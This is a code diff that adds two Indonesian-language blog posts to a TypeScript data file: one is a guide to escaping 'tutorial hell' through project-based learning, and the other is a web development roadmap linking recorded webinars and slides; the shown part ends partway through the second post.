@@ -16,6 +16,981 @@ export type BlogPost = {
 
 const blogs: Record<string, BlogPost> = {
 
+  "cara-belajar-coding-tanpa-tutorial-hell": {
+    title: "Cara Belajar Coding Tanpa Tutorial Hell: Framework 20/80 & Checklist Project Mandiri",
+    excerpt: "Panduan praktis keluar dari jebakan tutorial hell: pahami siklus Learn-Build-Stuck-Research-Ship, rasio waktu mingguan 20/80, aturan modifikasi 30%, dan 4 level ide project tanpa clone.",
+    content: `
+      <style>
+        .ah-hero { padding: 2rem 1.85rem; border-radius: 1.15rem; background: linear-gradient(135deg, hsl(var(--muted)) 0%, hsl(var(--card)) 100%); border: 1px solid hsl(var(--border)); margin-bottom: 2.25rem; box-sizing: border-box; max-width: 100%; }
+        .ah-badge { display: inline-flex; align-items: center; gap: 0.45rem; font-size: 0.75rem; font-weight: 700; text-transform: uppercase; letter-spacing: 0.06em; padding: 0.28rem 0.75rem; border-radius: 9999px; background: hsl(var(--primary)/0.1); color: hsl(var(--primary)); margin-bottom: 0.9rem; }
+        .ah-hero p { font-size: 1.03rem; line-height: 1.72; color: hsl(var(--foreground)); margin: 0 0 0.85rem; }
+        .ah-hero p:last-child { margin-bottom: 0; }
+        .ah-hero a { color: hsl(var(--foreground)); font-weight: 700; text-decoration: underline; text-underline-offset: 3px; }
+        .ah-section-title { font-size: 1.38rem; font-weight: 800; color: hsl(var(--foreground)); margin: 2.5rem 0 1rem; padding-left: 0.85rem; border-left: 3.5px solid hsl(var(--foreground)); letter-spacing: -0.015em; }
+        .ah-sub-title { font-size: 1.08rem; font-weight: 700; color: hsl(var(--foreground)); margin: 1.55rem 0 0.7rem; }
+        .ah-list { display: flex; flex-direction: column; gap: 0.8rem; margin: 1.1rem 0 1.85rem; }
+        .ah-list-item { display: flex; gap: 0.95rem; align-items: flex-start; padding: 1.05rem 1.2rem; border-radius: 0.85rem; border: 1px solid hsl(var(--border)); background: hsl(var(--card)); }
+        .ah-num { flex-shrink: 0; width: 1.85rem; height: 1.85rem; border-radius: 0.5rem; background: hsl(var(--foreground)); color: hsl(var(--background)); font-weight: 800; font-size: 0.8rem; display: flex; align-items: center; justify-content: center; margin-top: 0.1rem; }
+        .ah-list-body { font-size: 0.95rem; line-height: 1.65; color: hsl(var(--muted-foreground)); }
+        .ah-list-body strong { color: hsl(var(--foreground)); }
+        .ah-list-body code, .ah-table code, .ah-check-item code { font-size: 0.82rem; padding: 0.12rem 0.36rem; border-radius: 0.3rem; background: hsl(var(--muted)); color: hsl(var(--foreground)); border: 1px solid hsl(var(--border)/0.75); }
+        .ah-table-wrap { overflow-x: auto; -webkit-overflow-scrolling: touch; border: 1px solid hsl(var(--border)); border-radius: 0.85rem; margin: 1.1rem 0 1.75rem; background: hsl(var(--card)); max-width: 100%; }
+        .ah-table { width: 100%; border-collapse: collapse; font-size: 0.9rem; text-align: left; }
+        .ah-table th { background: hsl(var(--muted)/0.75); padding: 0.85rem 0.95rem; font-weight: 700; color: hsl(var(--foreground)); border-bottom: 1px solid hsl(var(--border)); white-space: nowrap; }
+        .ah-table td { padding: 0.85rem 0.95rem; border-bottom: 1px solid hsl(var(--border)/0.6); color: hsl(var(--muted-foreground)); vertical-align: middle; line-height: 1.55; }
+        .ah-table tr:last-child td { border-bottom: none; }
+        .ah-table td strong { color: hsl(var(--foreground)); }
+        .ah-link-wrap { display: flex; flex-wrap: wrap; gap: 0.4rem; }
+        .ah-link-btn { display: inline-flex; align-items: center; gap: 0.35rem; font-size: 0.79rem; font-weight: 700; padding: 0.32rem 0.68rem; border-radius: 0.5rem; border: 1.5px solid hsl(var(--foreground)); background: transparent; color: hsl(var(--foreground)); text-decoration: none; white-space: nowrap; transition: background 0.15s ease, color 0.15s ease; }
+        .ah-link-btn:hover { background: hsl(var(--foreground)); color: hsl(var(--background)); }
+        .ah-note { padding: 1.25rem 1.4rem; border-radius: 0.95rem; border: 1px solid hsl(var(--border)); background: hsl(var(--muted)/0.45); margin: 1.25rem 0 1.85rem; font-size: 0.95rem; line-height: 1.7; color: hsl(var(--foreground)); }
+        .ah-note ul { margin: 0.5rem 0 0; padding-left: 1.25rem; }
+        .ah-note li { margin-bottom: 0.38rem; }
+        .ah-note li:last-child { margin-bottom: 0; }
+        .ah-checklist { display: flex; flex-direction: column; gap: 0.58rem; margin: 1rem 0 2rem; }
+        .ah-check-item { display: flex; align-items: flex-start; gap: 0.72rem; padding: 0.85rem 1rem; border-radius: 0.75rem; border: 1px solid hsl(var(--border)); background: hsl(var(--card)); cursor: pointer; transition: border-color 0.15s ease, background 0.15s ease; font-size: 0.93rem; line-height: 1.55; color: hsl(var(--foreground)); }
+        .ah-check-item:hover { border-color: hsl(var(--foreground)/0.45); background: hsl(var(--muted)/0.35); }
+        .ah-check-item input[type="checkbox"] { width: 1rem; height: 1rem; margin-top: 0.22rem; flex-shrink: 0; accent-color: hsl(var(--foreground)); cursor: pointer; }
+        .ah-check-item:has(input:checked) { opacity: 0.72; text-decoration: line-through; background: hsl(var(--muted)/0.45); }
+        .ah-cta { padding: 1.6rem 1.7rem; border-radius: 1rem; border: 1px solid hsl(var(--border)); background: hsl(var(--card)); display: flex; flex-wrap: wrap; align-items: center; justify-content: space-between; gap: 1rem; margin-top: 2rem; }
+        .ah-cta-title { font-size: 1.05rem; font-weight: 700; color: hsl(var(--foreground)); margin: 0 0 0.25rem; }
+        .ah-cta-desc { font-size: 0.92rem; color: hsl(var(--muted-foreground)); margin: 0; }
+        .ah-cta-btn { display: inline-flex; align-items: center; gap: 0.45rem; font-size: 0.88rem; font-weight: 700; padding: 0.6rem 1.05rem; border-radius: 0.65rem; border: 1.5px solid hsl(var(--foreground)); background: transparent; color: hsl(var(--foreground)); text-decoration: none; white-space: nowrap; transition: background 0.15s ease, color 0.15s ease; }
+        .ah-cta-btn:hover { background: hsl(var(--foreground)); color: hsl(var(--background)); }
+        @media (max-width: 640px) {
+          .ah-hero { padding: 1.4rem 1.15rem; }
+          .ah-table th, .ah-table td { padding: 0.72rem 0.75rem; font-size: 0.84rem; }
+          .ah-list-item { padding: 0.95rem; gap: 0.75rem; }
+          .ah-cta { padding: 1.35rem 1.15rem; }
+        }
+      </style>
+
+      <div class="ah-hero">
+        <div class="ah-badge">
+          <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><polyline points="16 18 22 12 16 6"/><polyline points="8 6 2 12 8 18"/></svg>
+          Anti Tutorial Hell Framework
+        </div>
+        <p>Kalau lo mampir ke halaman ini gara-gara komen <strong>ANTIHELL</strong> di Instagram <a href="https://instagram.com/adityafakhrii" target="_blank" rel="noopener noreferrer">@adityafakhrii</a>, selamat datang!</p>
+        <p>Hampir semua pemula pernah ngalamin fase <strong>Tutorial Hell</strong>: udah tamat puluhan video, playlist fullstack dilahap habis, catatan penuh, tapi begitu buka VS Code tanpa video di sebelahnya langsung <em>blank</em>.</p>
+        <p>Masalahnya bukan otak lo yang nggak cocok ngoding. Masalahnya ada di <strong>cara belajar yang terlalu pasif</strong>. Di halaman ini gue rangkum framework konkret untuk memutus siklus tersebut.</p>
+      </div>
+
+      <h2 class="ah-section-title">Kenapa Tutorial Terasa Mudah, Tapi Nggak Nempel?</h2>
+      <p>Saat nonton tutorial, instruktur sudah memecahkan semua keputusan sulit buat lo: struktur folder, nama variabel, cara menangani edge case, sampai memperbaiki typo. Tugas otak lo saat itu cuma <strong>mengenali</strong> (<em>recognition</em>), bukan <strong>mengingat dan merancang</strong> (<em>recall &amp; problem solving</em>).</p>
+      <p>Skill ngoding baru benar-benar terbentuk ketika otak lo dipaksa menghadapi ketidakpastian: error merah di terminal, layout berantakan, atau state yang nggak update.</p>
+
+      <h2 class="ah-section-title">Siklus 5 Tahap Anti Tutorial Hell</h2>
+      <p>Berhenti mengukur progres dari berapa jam video yang sudah ditonton. Ganti menjadi siklus ini:</p>
+      <div class="ah-list">
+        <div class="ah-list-item">
+          <div class="ah-num">01</div>
+          <div class="ah-list-body"><strong>Learn (Secukupnya — Maks 20%):</strong> Pelajari konsep dasar saja sampai paham gambaran besarnya. Begitu paham cara kerja variabel, kondisi, loop, atau fungsi dasarnya, <strong>stop videonya</strong>.</div>
+        </div>
+        <div class="ah-list-item">
+          <div class="ah-num">02</div>
+          <div class="ah-list-body"><strong>Build (Langsung Mulai — 80%):</strong> Tutup tutorial, buat folder baru, dan kerjakan mini project versi lo sendiri dengan studi kasus berbeda.</div>
+        </div>
+        <div class="ah-list-item">
+          <div class="ah-num">03</div>
+          <div class="ah-list-body"><strong>Stuck (Fase Wajib &amp; Normal):</strong> Pasti mentok. Dan itu bagus! Di titik inilah pola berpikir engineering mulai terlatih.</div>
+        </div>
+        <div class="ah-list-item">
+          <div class="ah-num">04</div>
+          <div class="ah-list-body"><strong>Research (Terarah):</strong> Baca pesan error baris per baris, cek dokumentasi resmi, atau minta AI menjelaskan penyebab error-nya (jangan sekadar minta kode jadi).</div>
+        </div>
+        <div class="ah-list-item">
+          <div class="ah-num">05</div>
+          <div class="ah-list-body"><strong>Ship (Live &amp; Evaluasi):</strong> Deploy project ke internet (Vercel, Netlify, atau GitHub Pages) supaya ada garis finish nyata sebelum lanjut belajar topik baru.</div>
+        </div>
+      </div>
+
+      <h2 class="ah-section-title">Aturan Mingguan 20/80 (Contoh Jadwal 10 Jam/Minggu)</h2>
+      <div class="ah-table-wrap">
+        <table class="ah-table">
+          <thead>
+            <tr>
+              <th>Alokasi</th>
+              <th>Waktu</th>
+              <th>Aktivitas Utama</th>
+              <th>Target Output</th>
+            </tr>
+          </thead>
+          <tbody>
+            <tr>
+              <td><strong>20% Learn</strong></td>
+              <td>2 jam / minggu</td>
+              <td>Baca docs resmi atau tonton 1 topik spesifik secukupnya</td>
+              <td>Maksimal 1 halaman catatan inti</td>
+            </tr>
+            <tr>
+              <td><strong>80% Build &amp; Debug</strong></td>
+              <td>8 jam / minggu</td>
+              <td>Bangun mini project tanpa nyontek video step-by-step</td>
+              <td>1 fitur selesai + ter-commit ke Git</td>
+            </tr>
+          </tbody>
+        </table>
+      </div>
+
+      <div class="ah-note">
+        <strong>Aturan Darurat Kalau Masih Butuh Tutorial (Modifikasi Minimal 30%):</strong>
+        <ul>
+          <li>Ganti tema studi kasusnya (misal tutorial bikin daftar belanja, ubah jadi tracker pengeluaran kosan).</li>
+          <li>Tambahkan minimal <strong>2 fitur baru</strong> yang nggak ada di video (misal filter kategori + ringkasan total otomatis).</li>
+          <li>Ubah tampilan UI-nya pakai selera atau referensi desain lo sendiri.</li>
+        </ul>
+      </div>
+
+      <h2 class="ah-section-title">4 Level Ide Mini Project Tanpa Tutorial Clone</h2>
+      <div class="ah-table-wrap">
+        <table class="ah-table">
+          <thead>
+            <tr>
+              <th>Level</th>
+              <th>Fokus Skill</th>
+              <th>Ide Project Nyata</th>
+              <th>Referensi Belajar</th>
+            </tr>
+          </thead>
+          <tbody>
+            <tr>
+              <td><strong>01. DOM &amp; Logic</strong></td>
+              <td>HTML, CSS, JavaScript dasar, event &amp; <code>localStorage</code></td>
+              <td>Timer belajar Pomodoro + log sesi harian, kalkulator patungan nongkrong</td>
+              <td><a href="https://developer.mozilla.org/?ref=adityafakhri.id" target="_blank" rel="noopener noreferrer" class="ah-link-btn">MDN Web Docs <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><line x1="7" y1="17" x2="17" y2="7"/><polyline points="7 7 17 7 17 17"/></svg></a></td>
+            </tr>
+            <tr>
+              <td><strong>02. Fetch API</strong></td>
+              <td><code>fetch</code> / async-await, JSON parsing, loading &amp; error UI</td>
+              <td>Cek cuaca kota, pencari buku/film pakai public API</td>
+              <td><a href="https://web.dev/?ref=adityafakhri.id" target="_blank" rel="noopener noreferrer" class="ah-link-btn">web.dev <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><line x1="7" y1="17" x2="17" y2="7"/><polyline points="7 7 17 7 17 17"/></svg></a></td>
+            </tr>
+            <tr>
+              <td><strong>03. CRUD &amp; Auth</strong></td>
+              <td>State management, validasi form, database &amp; auth</td>
+              <td>Expense tracker bulanan, catatan snippet kode pribadi</td>
+              <td>
+                <div class="ah-link-wrap">
+                  <a href="https://react.dev/?ref=adityafakhri.id" target="_blank" rel="noopener noreferrer" class="ah-link-btn">React Docs <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><line x1="7" y1="17" x2="17" y2="7"/><polyline points="7 7 17 7 17 17"/></svg></a>
+                  <a href="https://nextjs.org/docs?ref=adityafakhri.id" target="_blank" rel="noopener noreferrer" class="ah-link-btn">Next.js Docs <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><line x1="7" y1="17" x2="17" y2="7"/><polyline points="7 7 17 7 17 17"/></svg></a>
+                </div>
+              </td>
+            </tr>
+            <tr>
+              <td><strong>04. Real Problem</strong></td>
+              <td>Deployment, UX nyata, feedback pengguna</td>
+              <td>Web registrasi event himpunan, katalog UMKM sekitar</td>
+              <td><a href="https://vercel.com/docs?ref=adityafakhri.id" target="_blank" rel="noopener noreferrer" class="ah-link-btn">Vercel Docs <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><line x1="7" y1="17" x2="17" y2="7"/><polyline points="7 7 17 7 17 17"/></svg></a></td>
+            </tr>
+          </tbody>
+        </table>
+      </div>
+
+      <h2 class="ah-section-title">Checklist 5 Langkah Sebelum Minta Bantuan AI Saat Stuck</h2>
+      <p>Centang urutan ini supaya AI nggak bikin lo ketagihan copy-paste tanpa paham:</p>
+      <div class="ah-checklist">
+        <label class="ah-check-item"><input type="checkbox" /><span><strong>Baca pesan error lengkap</strong> dan cek baris kode yang ditunjuk terminal atau console.</span></label>
+        <label class="ah-check-item"><input type="checkbox" /><span><strong>Tebak dulu penyebabnya selama 5 menit</strong> dan cek nilai variabel lewat <code>console.log()</code> atau debugger.</span></label>
+        <label class="ah-check-item"><input type="checkbox" /><span><strong>Tanya konsep, bukan langsung kode final:</strong> pakai prompt seperti <em>"Jelaskan kenapa state di baris ini tidak langsung ter-update, jangan langsung kasih kode full."</em></span></label>
+        <label class="ah-check-item"><input type="checkbox" /><span><strong>Ketik ulang perbaikannya sendiri</strong> sambil memastikan lo mengerti fungsi tiap baris.</span></label>
+        <label class="ah-check-item"><input type="checkbox" /><span><strong>Tulis 1 kalimat ringkasan bug &amp; solusinya</strong> di catatan belajar lo biar nggak lupa minggu depan.</span></label>
+      </div>
+
+      <div class="ah-cta">
+        <div>
+          <p class="ah-cta-title">Follow @adityafakhrii</p>
+          <p class="ah-cta-desc">Untuk tips ngoding, AI engineering, dan Speaker Journey lainnya di Instagram.</p>
+        </div>
+        <a href="https://instagram.com/adityafakhrii" target="_blank" rel="noopener noreferrer" class="ah-cta-btn">
+          Kunjungi @adityafakhrii
+          <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><line x1="7" y1="17" x2="17" y2="7"/><polyline points="7 7 17 7 17 17"/></svg>
+        </a>
+      </div>
+    `,
+    date: "9 Des 2026",
+    readTime: "6 min read",
+    category: "Web & Coding",
+    author: "Aditya Fakhri Riansyah",
+    tags: ["Belajar Coding", "Tutorial Hell", "Web Development", "Project Mandiri", "AI Learning"],
+    imageSrc: "/images/blog/cara-belajar-coding-tanpa-tutorial-hell.webp",
+    relatedPosts: ["roadmap-belajar-coding-2027", "roadmap-web-dev-react-sampai-vibe-coding", "checklist-portfolio-developer-2026"],
+    isoDate: "2026-12-09T12:00:00.000Z",
+  },
+
+  "roadmap-web-dev-react-sampai-vibe-coding": {
+    title: "Roadmap Belajar Web Development: Dari Basic React JS sampai Vibe Coding (Plus Rekaman 5 Kelas Online)",
+    excerpt: "Panduan lengkap belajar web development dari nol hingga siap terima project dan memanfaatkan AI/Vibe Coding, lengkap dengan akses rekaman dan slide materi dari 5 webinar & workshop.",
+    content: `
+      <style>
+        .wd-hero { padding: 2rem 1.85rem; border-radius: 1.15rem; background: linear-gradient(135deg, hsl(var(--muted)) 0%, hsl(var(--card)) 100%); border: 1px solid hsl(var(--border)); margin-bottom: 2.25rem; box-sizing: border-box; max-width: 100%; }
+        .wd-badge { display: inline-flex; align-items: center; gap: 0.45rem; font-size: 0.75rem; font-weight: 700; text-transform: uppercase; letter-spacing: 0.06em; padding: 0.28rem 0.75rem; border-radius: 9999px; background: hsl(var(--primary)/0.1); color: hsl(var(--primary)); margin-bottom: 0.9rem; }
+        .wd-hero p { font-size: 1.03rem; line-height: 1.72; color: hsl(var(--foreground)); margin: 0 0 0.85rem; }
+        .wd-hero p:last-child { margin-bottom: 0; }
+        .wd-hero a { color: hsl(var(--foreground)); font-weight: 700; text-decoration: underline; text-underline-offset: 3px; }
+        .wd-stage { padding: 1.45rem 1.5rem; border-radius: 1rem; border: 1px solid hsl(var(--border)); background: hsl(var(--card)); margin: 1.5rem 0; box-sizing: border-box; }
+        .wd-stage-head { display: flex; flex-wrap: wrap; align-items: center; gap: 0.65rem; margin-bottom: 0.85rem; }
+        .wd-stage-pill { display: inline-flex; align-items: center; font-size: 0.73rem; font-weight: 800; letter-spacing: 0.04em; text-transform: uppercase; padding: 0.22rem 0.6rem; border-radius: 0.4rem; background: hsl(var(--foreground)); color: hsl(var(--background)); }
+        .wd-stage h2 { font-size: 1.24rem; font-weight: 800; color: hsl(var(--foreground)); margin: 0; letter-spacing: -0.01em; }
+        .wd-stage p { font-size: 0.95rem; line-height: 1.65; color: hsl(var(--muted-foreground)); margin: 0 0 0.75rem; }
+        .wd-stage ul { margin: 0 0 1.1rem; padding-left: 1.25rem; }
+        .wd-stage li { font-size: 0.94rem; line-height: 1.65; color: hsl(var(--muted-foreground)); margin-bottom: 0.42rem; }
+        .wd-stage li strong { color: hsl(var(--foreground)); }
+        .wd-stage code { font-size: 0.82rem; padding: 0.12rem 0.36rem; border-radius: 0.3rem; background: hsl(var(--muted)); color: hsl(var(--foreground)); border: 1px solid hsl(var(--border)/0.75); }
+        .wd-session { padding: 1.05rem 1.15rem; border-radius: 0.8rem; border: 1px solid hsl(var(--border)); background: hsl(var(--muted)/0.4); margin-top: 0.85rem; }
+        .wd-session-meta { font-size: 0.78rem; font-weight: 700; text-transform: uppercase; letter-spacing: 0.04em; color: hsl(var(--muted-foreground)); margin: 0 0 0.25rem; }
+        .wd-session-title { font-size: 0.97rem; font-weight: 700; color: hsl(var(--foreground)); margin: 0 0 0.75rem; }
+        .wd-links { display: flex; flex-wrap: wrap; gap: 0.5rem; }
+        .wd-link-btn { display: inline-flex; align-items: center; gap: 0.4rem; font-size: 0.82rem; font-weight: 700; padding: 0.42rem 0.82rem; border-radius: 0.55rem; border: 1.5px solid hsl(var(--foreground)); background: hsl(var(--card)); color: hsl(var(--foreground)); text-decoration: none; white-space: nowrap; transition: background 0.15s ease, color 0.15s ease; }
+        .wd-link-btn:hover { background: hsl(var(--foreground)); color: hsl(var(--background)); }
+        .wd-cta { padding: 1.6rem 1.7rem; border-radius: 1rem; border: 1px solid hsl(var(--border)); background: hsl(var(--card)); display: flex; flex-wrap: wrap; align-items: center; justify-content: space-between; gap: 1rem; margin-top: 2rem; }
+        .wd-cta-title { font-size: 1.05rem; font-weight: 700; color: hsl(var(--foreground)); margin: 0 0 0.25rem; }
+        .wd-cta-desc { font-size: 0.92rem; color: hsl(var(--muted-foreground)); margin: 0; }
+        .wd-cta-btn { display: inline-flex; align-items: center; gap: 0.45rem; font-size: 0.88rem; font-weight: 700; padding: 0.6rem 1.05rem; border-radius: 0.65rem; border: 1.5px solid hsl(var(--foreground)); background: transparent; color: hsl(var(--foreground)); text-decoration: none; white-space: nowrap; transition: background 0.15s ease, color 0.15s ease; }
+        .wd-cta-btn:hover { background: hsl(var(--foreground)); color: hsl(var(--background)); }
+        @media (max-width: 640px) {
+          .wd-hero { padding: 1.4rem 1.15rem; }
+          .wd-stage { padding: 1.15rem 1.05rem; }
+          .wd-cta { padding: 1.35rem 1.15rem; }
+        }
+      </style>
+
+      <div class="wd-hero">
+        <div class="wd-badge">
+          <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><polygon points="5 3 19 12 5 21 5 3"/></svg>
+          5 Recorded Sessions + Slides
+        </div>
+        <p>Kalau lo mampir ke halaman ini gara-gara komen <strong>WEBDEV</strong> di Instagram <a href="https://instagram.com/adityafakhrii" target="_blank" rel="noopener noreferrer">@adityafakhrii</a>, selamat datang!</p>
+        <p>Dalam rentang Mei 2025 sampai Maret 2026, gue mengisi 5 sesi webinar dan workshop online yang ternyata membentuk satu jalur belajar web development yang utuh: mulai dari fondasi nol, React JS, personal branding biar siap terima project, sampai Vibe Coding bareng AI.</p>
+        <p>Di bawah ini gue susun roadmap ringkasnya beserta <strong>link langsung ke rekaman YouTube dan slide materi</strong> dari kelima sesi tersebut supaya lo bisa langsung belajar mandiri.</p>
+      </div>
+
+      <div class="wd-stage">
+        <div class="wd-stage-head">
+          <span class="wd-stage-pill">Tahap 01</span>
+          <h2>Pondasi &amp; Roadmap Programmer (Mulai dari Nol)</h2>
+        </div>
+        <p>Sebelum loncat ke framework atau AI coding, pastikan fondasi dasar ini sudah rapi:</p>
+        <ul>
+          <li><strong>Logika &amp; Algoritma:</strong> variabel, kondisi, perulangan, fungsi, dan cara memecah masalah.</li>
+          <li><strong>Struktur Data Dasar:</strong> array, object/map, dan pengolahan list data.</li>
+          <li><strong>HTML, CSS, &amp; JavaScript Fundamental:</strong> layout Flexbox/Grid, DOM, event, serta <code>fetch</code> API.</li>
+          <li><strong>Version Control (Git &amp; GitHub):</strong> commit rapi, branching, dan menyimpan progres belajar secara publik.</li>
+        </ul>
+        <div class="wd-session">
+          <p class="wd-session-meta">Sesi #01 · Chayon Masterclass (3 Mei 2025)</p>
+          <p class="wd-session-title">Roadmap Menjadi Programmer Profesional: Dari Nol Sampai Pro</p>
+          <div class="wd-links">
+            <a href="https://youtu.be/JDOhYebLaCw?ref=adityafakhri.id" target="_blank" rel="noopener noreferrer" class="wd-link-btn">Tonton Rekaman YouTube <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><line x1="7" y1="17" x2="17" y2="7"/><polyline points="7 7 17 7 17 17"/></svg></a>
+            <a href="https://docs.google.com/presentation/d/1tbQUYvYjsHN5Sl7NyPcjjBTnY4NZjYat3yasWCuw29o/edit?usp=sharing&amp;ref=adityafakhri.id" target="_blank" rel="noopener noreferrer" class="wd-link-btn">Lihat Slide Materi <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><line x1="7" y1="17" x2="17" y2="7"/><polyline points="7 7 17 7 17 17"/></svg></a>
+          </div>
+        </div>
+      </div>
+
+      <div class="wd-stage">
+        <div class="wd-stage-head">
+          <span class="wd-stage-pill">Tahap 02</span>
+          <h2>Kuasai 1 Framework Frontend (Basic React JS + Portfolio)</h2>
+        </div>
+        <p>Setelah nyaman dengan JavaScript murni, pilih satu framework modern dan bangun 1 studi kasus nyata (bukan cuma nonton):</p>
+        <ul>
+          <li>Pahami konsep inti <strong>Components</strong>, <strong>Props</strong>, dan <strong>State</strong>.</li>
+          <li>Bangun fitur nyata seperti pencarian (<em>search</em>), filter, dan manajemen daftar data.</li>
+          <li>Biasakan memecah UI menjadi komponen modular agar mudah dirawat.</li>
+        </ul>
+        <div class="wd-session">
+          <p class="wd-session-meta">Sesi #03 · Dunia Coding Academy (18–19 Juli 2025)</p>
+          <p class="wd-session-title">Workshop Basic React JS: Bangun Website Perpustakaan</p>
+          <div class="wd-links">
+            <a href="https://youtu.be/B9XmU5tklrs?ref=adityafakhri.id" target="_blank" rel="noopener noreferrer" class="wd-link-btn">Rekaman Day 1 <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><line x1="7" y1="17" x2="17" y2="7"/><polyline points="7 7 17 7 17 17"/></svg></a>
+            <a href="https://youtu.be/1OGmf6ve5y0?ref=adityafakhri.id" target="_blank" rel="noopener noreferrer" class="wd-link-btn">Rekaman Day 2 <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><line x1="7" y1="17" x2="17" y2="7"/><polyline points="7 7 17 7 17 17"/></svg></a>
+            <a href="https://docs.google.com/presentation/d/1284ZvzWPA43_kpwd5D5tUm_WDj5r288dJ6e92Y5Fs1A/edit?usp=sharing&amp;ref=adityafakhri.id" target="_blank" rel="noopener noreferrer" class="wd-link-btn">Slide Day 1 <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><line x1="7" y1="17" x2="17" y2="7"/><polyline points="7 7 17 7 17 17"/></svg></a>
+            <a href="https://docs.google.com/presentation/d/1za7BJYLiuaFBY3I92u25O0P8Wxm_xlgIvVNkCnfaBhI/edit?usp=sharing&amp;ref=adityafakhri.id" target="_blank" rel="noopener noreferrer" class="wd-link-btn">Slide Day 2 <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><line x1="7" y1="17" x2="17" y2="7"/><polyline points="7 7 17 7 17 17"/></svg></a>
+          </div>
+        </div>
+      </div>
+
+      <div class="wd-stage">
+        <div class="wd-stage-head">
+          <span class="wd-stage-pill">Tahap 03</span>
+          <h2>Akselerasi dengan AI Assist &amp; Vibe Coding</h2>
+        </div>
+        <p>Begitu fondasi dan cara baca kode sudah terbentuk, manfaatkan AI coding tools untuk memangkas waktu dari ide sampai aplikasi live:</p>
+        <ul>
+          <li>Gunakan <strong>Bolt / v0</strong> untuk prototyping landing page produk cepat.</li>
+          <li>Gunakan workflow <strong>Lovable → GitHub → Local Development (Antigravity / IDE) → Deploy</strong> agar proyek AI tetap rapi, bisa dikustomisasi, dan siap dijadikan portfolio nyata.</li>
+          <li>Selalu review alur kode, validasi data, dan pastikan aplikasi benar-benar bisa diakses publik.</li>
+        </ul>
+        <div class="wd-session">
+          <p class="wd-session-meta">Sesi #02 · KelasFullstack by CODEPOLITAN (3 Juli 2025)</p>
+          <p class="wd-session-title">Membuat Landing Page Produk Pro dengan AI Assist Coding</p>
+          <div class="wd-links">
+            <a href="https://www.youtube.com/live/hfdJPrgO-zk?ref=adityafakhri.id" target="_blank" rel="noopener noreferrer" class="wd-link-btn">Tonton Rekaman YouTube <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><line x1="7" y1="17" x2="17" y2="7"/><polyline points="7 7 17 7 17 17"/></svg></a>
+            <a href="https://www.canva.com/design/DAGr6N5jvG8/TEeme4vMbPU3pMBHyOdGOA/edit?utm_content=DAGr6N5jvG8&amp;utm_campaign=designshare&amp;utm_medium=link2&amp;utm_source=sharebutton&amp;ref=adityafakhri.id" target="_blank" rel="noopener noreferrer" class="wd-link-btn">Lihat Slide Materi <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><line x1="7" y1="17" x2="17" y2="7"/><polyline points="7 7 17 7 17 17"/></svg></a>
+          </div>
+        </div>
+        <div class="wd-session">
+          <p class="wd-session-meta">Sesi #05 · Dunia Coding Academy (14–15 Maret 2026)</p>
+          <p class="wd-session-title">Ngabuburit Produktif: Bikin Aplikasi THR Kaget Digital dengan Vibe Coding</p>
+          <div class="wd-links">
+            <a href="https://docs.google.com/presentation/d/1lAhjfmTmX4TnKUcXH8Bf3O_olbh6cZ3MIggczmszbJU/edit?usp=sharing&amp;ref=adityafakhri.id" target="_blank" rel="noopener noreferrer" class="wd-link-btn">Materi Hari ke-1 <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><line x1="7" y1="17" x2="17" y2="7"/><polyline points="7 7 17 7 17 17"/></svg></a>
+            <a href="https://docs.google.com/presentation/d/1bFVOhZ1sBHSLiyslAb9fxI02T4uPbBp_Mo1kgraEntw/edit?usp=sharing&amp;ref=adityafakhri.id" target="_blank" rel="noopener noreferrer" class="wd-link-btn">Materi Hari ke-2 <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><line x1="7" y1="17" x2="17" y2="7"/><polyline points="7 7 17 7 17 17"/></svg></a>
+          </div>
+        </div>
+      </div>
+
+      <div class="wd-stage">
+        <div class="wd-stage-head">
+          <span class="wd-stage-pill">Tahap 04</span>
+          <h2>Personal Branding, Portfolio &amp; Siap Terima Project</h2>
+        </div>
+        <p>Skill teknis saja tidak cukup kalau orang lain tidak tahu apa yang bisa lo kerjakan:</p>
+        <ul>
+          <li>Bangun online presence (GitHub rapi, LinkedIn, atau sharing proses belajar).</li>
+          <li>Siapkan portfolio yang benar-benar live dan menyelesaikan masalah nyata.</li>
+          <li>Latih cara pitching ke HRD dan klien: jelaskan <strong>masalah, solusi, dan dampaknya</strong>, bukan cuma daftar bahasa pemrograman.</li>
+          <li>Gunakan tools kolaborasi seperti Notion, Git PR, dan komunikasi proyek yang terstruktur agar klien betah.</li>
+        </ul>
+        <div class="wd-session">
+          <p class="wd-session-meta">Sesi #04 · Qwords Digital Sprint (25 Juli 2025)</p>
+          <p class="wd-session-title">Belajar Bikin Website 10 Hari, Langsung Siap Terima Project!</p>
+          <div class="wd-links">
